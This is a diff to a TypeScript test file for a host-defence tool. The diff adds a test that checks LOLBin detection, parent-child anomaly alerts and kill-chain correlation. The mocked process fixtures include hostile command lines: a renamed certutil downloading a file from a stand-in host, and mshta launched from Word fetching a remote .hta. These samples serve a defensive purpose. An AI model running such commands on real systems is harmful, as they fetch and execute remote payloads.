@@ -691,7 +691,7 @@ test('Watchdog & Alert Inbox v2.0: deduplica alertas por fingerprint, soporta ac
     assert.equal(listData.items[0]?.occurrences, 2);
 
     const health1 = (await (await makeReq(app, '/api/health')).json()) as { version: string; openHighAlerts: number };
-    assert.equal(health1.version, '2.5.0');
+    assert.equal(health1.version, '2.6.0');
     assert.equal(health1.openHighAlerts, 1);
 
     // Ack reduce openHighAlerts a 0
@@ -1038,6 +1038,100 @@ test('Motor de Correlación Kill-Chain v2.5 (Capa 2.5): fusiona etapas, 0 FP ais
       body: '{}',
     });
     assert.equal(muteRes.status, 400);
+  } finally {
+    close();
+  }
+});
+
+test('Auditoría de Procesos LOLBins v2.6: OriginalFileName renombrado, Padre-Hijo anómalo, 0 FP y Kill-Chain', async () => {
+  const { app, token, close } = createDefenderApp({
+    projectRoot,
+    dbPath: ':memory:',
+    expectedPort: 4317,
+    collectProcessesOverride: async () => ({
+      checkedAt: new Date().toISOString(),
+      processes: [
+        // 1. Masquerading: certutil.exe renombrado como updater.exe -> CRITICAL non-suppressible
+        {
+          pid: 5001,
+          ppid: 1000,
+          name: 'updater.exe',
+          parentName: 'explorer.exe',
+          executablePath: 'C:\\Users\\Public\\updater.exe',
+          originalFilename: 'CertUtil.exe',
+          commandLine: 'updater.exe -urlcache -f https://cdn.invalid/a.bin',
+        },
+        // 2. Padre-Hijo anómalo: WINWORD.EXE -> mshta.exe -> HIGH
+        {
+          pid: 5002,
+          ppid: 2000,
+          name: 'mshta.exe',
+          parentName: 'WINWORD.EXE',
+          executablePath: 'C:\\Windows\\System32\\mshta.exe',
+          originalFilename: 'MSHTA.EXE',
+          commandLine: 'mshta.exe https://drop.invalid/doc.hta',
+        },
+        // 3. Procesos legítimos -> 0 FP
+        {
+          pid: 5003,
+          ppid: 1000,
+          name: 'notepad.exe',
+          parentName: 'explorer.exe',
+          executablePath: 'C:\\Windows\\System32\\notepad.exe',
+          originalFilename: 'NOTEPAD.EXE',
+          commandLine: 'notepad.exe notas.txt',
+        },
+        {
+          pid: 5004,
+          ppid: 3000,
+          name: 'cmd.exe',
+          parentName: 'chrome.exe',
+          executablePath: 'C:\\Windows\\System32\\cmd.exe',
+          originalFilename: 'Cmd.Exe',
+          commandLine: 'cmd.exe /c echo ok',
+        },
+      ],
+    }),
+  });
+  try {
+    const res = await makeReq(app, '/api/detection/processes/audit-now', {
+      method: 'POST',
+      headers: { 'x-cortana-token': token, 'content-type': 'application/json' },
+      body: '{}',
+    });
+    assert.equal(res.status, 200);
+    const data = (await res.json()) as {
+      available: boolean;
+      totalProcesses: number;
+      alertsCreated: number;
+      findings: Array<{ ruleId: string; severity: string }>;
+    };
+    assert.equal(data.available, true);
+    assert.equal(data.totalProcesses, 4);
+    assert.equal(data.findings.length, 2);
+    assert.equal(data.alertsCreated, 2);
+
+    const alRes = await makeReq(app, '/api/alerts?status=open', { headers: { 'x-cortana-token': token } });
+    const alData = (await alRes.json()) as { items: Array<{ id: string; source: string; severity: string }> };
+    const masq = alData.items.find((a) => a.source === 'process_lolbins' && a.severity === 'critical');
+    assert.ok(masq, 'Debe existir alerta CRITICAL por LOLBin renombrado');
+
+    // Playbook pb-process-lolbins y Mute bloqueado (400) para masquerading
+    const pbRes = await makeReq(app, `/api/alerts/${masq.id}/playbook`, { headers: { 'x-cortana-token': token } });
+    assert.equal(((await pbRes.json()) as { playbook: { id: string } }).playbook.id, 'pb-process-lolbins');
+
+    const muteRes = await makeReq(app, `/api/alerts/${masq.id}/mute`, {
+      method: 'POST',
+      headers: { 'x-cortana-token': token, 'content-type': 'application/json' },
+      body: '{}',
+    });
+    assert.equal(muteRes.status, 400);
+
+    // Kill-Chain correlaciona defense_evasion (masquerading) + execution (parent-child)
+    const kcRes = await makeReq(app, '/api/detection/killchain', { headers: { 'x-cortana-token': token } });
+    const kcData = (await kcRes.json()) as { correlations: Array<{ ruleId: string }> };
+    assert.equal(kcData.correlations.length, 1);
+    assert.equal(kcData.correlations[0]!.ruleId, 'kc-defense-evasion-combo');
   } finally {
     close();
   }
